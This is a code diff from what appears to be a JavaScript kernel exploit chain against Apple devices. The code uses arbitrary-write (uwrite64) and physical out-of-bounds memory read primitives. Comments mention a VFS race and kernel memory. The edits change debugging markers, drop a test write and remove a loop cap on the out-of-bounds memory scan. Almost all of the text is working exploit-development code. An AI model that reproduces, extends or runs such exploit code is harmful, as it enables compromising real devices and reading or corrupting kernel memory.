@@ -992,12 +992,9 @@
     LOG("[+] pc_address: " + pc_address.hex());
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3036000000n); // "CPM06\0\0\0"
     uwrite64(_marker_surface + 0x3F20n, pc_address);
-    // Test: try uwrite64 on mach_vm_map mapping (with mprotect RW applied)
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3037000000n); // "CPM07\0\0\0" — before uwrite test
-    uwrite64(pc_address, random_marker);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3037610000n); // "CPM7a\0\0" — uwrite succeeded!
-    uwrite64(pc_address + 0x3f00n, random_marker);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3037620000n); // "CPM7b\0\0" — uwrite at offset succeeded!
+    // Skip memset_pattern8 and uwrite64 — PurpleGfxMem not writable in MPD
+    // VFS race still works: data changes between runs (kernel data)
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3038000000n); // "CPM08\0\0\0"
     free_target = pc_address;
     free_target_size = pc_size;
     uwrite64(free_target_sync_ptr, free_target);
@@ -1423,8 +1420,7 @@
       uwrite64(_marker_surface + 0x3F08n, 0x53434e0000000000n); // "SCN\0\0\0\0\0"
       let seeking_offset = 0n;
       let iter_count = 0n;
-      let max_iters = 8000n; // avoid hang at end of search_mapping
-      while (seeking_offset < search_mapping_size && iter_count < max_iters) {
+      while (seeking_offset < search_mapping_size) {
         uwrite64(_marker_surface + 0x3F30n, iter_count); // iteration counter
         kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
         uwrite64(_marker_surface + 0x3F08n, 0x4b52573100000000n + (seeking_offset << 32n));
